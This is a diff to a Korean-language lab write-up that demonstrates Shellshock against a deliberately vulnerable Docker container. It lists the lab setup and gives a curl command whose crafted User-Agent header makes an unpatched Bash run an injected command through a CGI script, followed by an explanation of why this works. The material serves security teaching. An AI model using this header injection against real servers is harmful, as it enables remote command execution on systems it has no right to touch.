@@ -31,23 +31,26 @@ Bash는 자식 프로세스로 함수를 넘길 때 환경 변수 테이블에 �
 
 #### -PoC
 ##### 공격자 세팅
-- Operating System: Ubuntu 26.04.1 LTS (해당 실습에서는 공격자의 OS가 무관하다.)
-- Kernel: Linux 6.18.58.1-microsoft-standard-WSL2
-- Architecture: x86-64>
+• Operating System: Ubuntu 26.04.1 LTS     (해당 실습에서는 공격자의 OS가 무관하다.)
+• Kernel: Linux 6.18.58.1-microsoft-standard-WSL2
+• Architecture: x86-64>
 
 ##### 피해 서버 세팅
-- Operating System: Ubuntu 20.04
-- Bash: v4.3 (Unpatched) (해당 실습의 핵심 부분이다. 취약점이 작동하는 버전이다.)
-- Web Server: Apache 2.4
-- Architecture: x86-64 
+• Operating System: Ubuntu 20.04
+• Bash: v4.3 (Unpatched) (해당 실습의 핵심 부분이다. 취약점이 작동하는 버전이다.)
+• Web Server: Apache 2.4
+• Architecture: x86-64 
 
 ##### 사용한 명령어 & 결과
-`demian@DESKTOP-OJ0TVB0:~$ docker run -d -p 8080:80 --name shellshock shellshock-lab`
-<!--도커를이용하여 취약한 서버를 8080포트로 띄움-->
+
+```bash
+demian@DESKTOP-OJ0TVB0:~$ docker run -d -p 8080:80 --name shellshock shellshock-lab
+# 도커를이용하여 취약한 서버를 8080포트로 띄움--
 
 `demian@DESKTOP-OJ0TVB0:~$ curl -H "User-Agent: () { :;}; echo; echo; echo PWNED"
 `http:/ / localhost:8080/ cgi-bin/ test.cgi`
-<!--User-Agent 라는 입구를 통해 localhost:8080에 명령을 보냄-->
+# User-Agent 라는 입구를 통해 localhost:8080에 명령을 보냄
+```
 
 () { :;}; 해당 부분이 핵심인데, Apache가 함수가 담긴 환경변수를 Bash에 전달하는 과정에서 Bash가 그 함수를 정의한 뒤 뒤에 붙은 echo; echo; echo PWNED라는 명령까지 실행함. (이때 권한은 서비스를 돌리고 있는 권한으로 작동함.)
 
